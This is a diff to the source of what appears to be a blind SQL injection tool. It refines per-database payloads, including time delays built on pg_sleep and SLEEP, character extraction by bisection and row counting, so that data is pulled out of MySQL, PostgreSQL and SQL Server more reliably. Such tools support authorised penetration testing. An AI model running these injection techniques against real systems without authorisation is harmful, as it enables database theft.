@@ -202,7 +202,7 @@ def _pgsqlRow(columns, table, offset):
 
 
 def _mssqlRow(columns, table, offset):
-    body = ("+'%s'+" % COL_SEP).join("COALESCE(CAST(%s AS VARCHAR(MAX)),'NULL')" % _identBracket(_) for _ in columns)
+    body = ("+'%s'+" % COL_SEP).join("COALESCE(CAST(%s AS NVARCHAR(MAX)),'NULL')" % _identBracket(_) for _ in columns)
     return "(SELECT %s FROM %s ORDER BY 1 OFFSET %d ROWS FETCH NEXT 1 ROWS ONLY)" % (body, _mssqlFrom(table), offset)
 
 
@@ -263,7 +263,7 @@ DIALECTS = OrderedDict((
         fingerprint="(SELECT version()) LIKE 'PostgreSQL%'",
         length=lambda expr: "LENGTH((%s))" % expr,
         ordinal=lambda expr, pos: "ASCII(SUBSTRING((%s),%d,1))" % (expr, pos),
-        delay=lambda cond, secs: "(CASE WHEN (%s) THEN (SELECT 1 FROM pg_sleep(%d)) ELSE 0 END)" % (cond, secs),
+        delay=lambda cond, secs: "(CASE WHEN (%s) THEN (SELECT 1 FROM pg_sleep(%d)) ELSE 0 END)=1" % (cond, secs),    # Note: OR requires a boolean operand
         banner="version()",
         currentUser="CURRENT_USER",
         currentDb="CURRENT_DATABASE()",
@@ -278,8 +278,8 @@ DIALECTS = OrderedDict((
     ("MySQL", Dialect(
         fingerprint="@@VERSION_COMMENT IS NOT NULL",
         length=lambda expr: "CHAR_LENGTH((%s))" % expr,
-        ordinal=lambda expr, pos: "ASCII(SUBSTRING((%s),%d,1))" % (expr, pos),
-        delay=lambda cond, secs: "IF((%s),SLEEP(%d),0)" % (cond, secs),
+        ordinal=lambda expr, pos: "ORD(CONVERT(SUBSTRING((%s),%d,1) USING ucs2))" % (expr, pos),   # ASCII() returns only the leading byte of non-ASCII
+        delay=lambda cond, secs: "(SELECT 1 FROM (SELECT(IF((%s),SLEEP(%d),0)))x)" % (cond, secs),  # Note: derived table is evaluated only once (instead of once per row)
         banner="VERSION()",
         currentUser="CURRENT_USER()",
         currentDb="DATABASE()",
@@ -1129,7 +1129,7 @@ def _makeOracle(slot, endpoint, dbmsHint=None, threshold=None):
             return time.time() - start
 
         def truth(condition):
-            margin = max(0.5, conf.timeSec * 0.25)      # ambiguity band around the threshold
+            margin = conf.timeSec * 0.25                # ambiguity band around the threshold
             for _attempt in range(3):
                 dt = _elapsed(condition)
                 if dt is None:
@@ -1240,9 +1240,8 @@ def _inferChar(truth, dialect, expr, pos):
     """Recover one character's codepoint by bisection: the printable-ASCII range first
     (fast, ~log2(95) probes), widening to the full Unicode range only when the codepoint
     proves to be above it - so non-ASCII/UTF-8 data is recovered rather than silently
-    mangled into a wrong printable char. Control bytes below CHAR_MIN surface as '?'.
-    (MySQL's ASCII() yields the leading byte of a multibyte char, not its codepoint - a
-    documented limitation; the codepoint-returning dialects recover exactly.)"""
+    mangled into a wrong printable char. Control bytes below CHAR_MIN surface as '?'
+    (as well as characters outside of the BMP in case of MySQL)."""
 
     ordExpr = dialect.ordinal(expr, pos)
     if not truth("%s>=%d" % (ordExpr, CHAR_MIN)):
@@ -1364,7 +1363,8 @@ def _inferCount(infer, expr, label):
     # Recover a COUNT(*). Distinguish an INCONCLUSIVE oracle (`infer` returns None) from a genuine
     # numeric answer: an inconclusive count must NOT collapse to 0 (which would present an unavailable
     # catalog/table as a confirmed-empty one). Returns an int, or None when the count is unknown.
-    raw = infer("(SELECT COUNT(*) %s)" % expr)
+    # Note: PostgreSQL and Microsoft SQL Server refuse string functions (e.g. SUBSTRING) on a number
+    raw = infer("(SELECT CAST(COUNT(*) AS CHAR(10)) %s)" % expr)
     if raw is None:
         logger.warning("%s count is inconclusive, so the result might be incomplete" % label)
         return None
